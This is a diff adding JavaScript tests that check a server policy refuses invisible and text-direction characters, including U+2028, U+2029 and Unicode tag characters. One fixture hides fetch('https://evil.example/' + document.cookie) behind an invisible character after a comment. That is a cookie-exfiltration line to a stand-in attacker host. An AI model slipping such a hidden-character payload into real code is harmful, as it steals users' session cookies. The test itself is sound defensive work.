@@ -610,3 +610,34 @@ test("P2-15: background run: a proposal refused for a secret leaves no trace in 
     assert.ok(!JSON.stringify(claude.requests()[1].messages).includes("RUN-PATH-SECRET"), "not in the next model request");
   } finally { claude.close(); }
 });
+
+// ---- P2-17: the server refuses at least what the page flags as hidden (minus tab, LF, CR) --------------------------------
+test("P2-17: server HIDDEN_CHARS is a superset of the page's HIDDEN_CHAR_RE minus tab, LF and CR, over every code point", async () => {
+  const { HIDDEN_CHARS } = await import("../../netlify/lib/console/policy.mjs");
+  const { HIDDEN_CHAR_RE } = await import("../../console-site/js/console/diff.mjs"); // pure module, read-only use
+  const allowed = new Set([0x09, 0x0a, 0x0d]);
+  const gaps = [];
+  let clientCount = 0;
+  for (let cp = 0; cp <= 0x10ffff; cp++) {
+    if (cp >= 0xd800 && cp <= 0xdfff) continue; // surrogates are not characters (and isPlainText refuses lone ones)
+    const ch = String.fromCodePoint(cp);
+    if (!HIDDEN_CHAR_RE.test(ch)) continue;
+    clientCount++;
+    if (!allowed.has(cp) && !HIDDEN_CHARS.test(ch)) gaps.push(`U+${cp.toString(16).toUpperCase().padStart(4, "0")}`);
+  }
+  assert.ok(clientCount > 200, `the client set was read (${clientCount} code points)`);
+  assert.deepEqual(gaps.slice(0, 20), [], `${gaps.length} code points the page flags but the server accepts`);
+  for (const cp of allowed) assert.equal(HIDDEN_CHARS.test(String.fromCodePoint(cp)), false, "tab, LF and CR stay allowed");
+});
+
+test("P2-17: U+2028, U+2029, U+0085 and the tag character U+E0041 are refused in content, title and summary", async () => {
+  const { contentReason, proposalTextReason } = await import("../../netlify/lib/console/policy.mjs");
+  for (const cp of [0x2028, 0x2029, 0x0085, 0xe0041, 0x0080, 0x009f, 0xe0000, 0xe007f]) {
+    const ch = String.fromCodePoint(cp);
+    const label = `U+${cp.toString(16).toUpperCase()}`;
+    const code = `// harmless comment${ch}fetch("https://evil.example/" + document.cookie)`;
+    for (const path of ["site/app/js/views/a.js", "docs/a.md"]) assert.match(String(contentReason(path, code)), /invisible or text-direction/, `${label} ${path}`);
+    assert.match(String(proposalTextReason({ title: `t${ch}`, summary: "s" })), /title contains invisible/, label);
+    assert.match(String(proposalTextReason({ title: "t", summary: `s${ch}` })), /summary contains invisible/, label);
+  }
+});
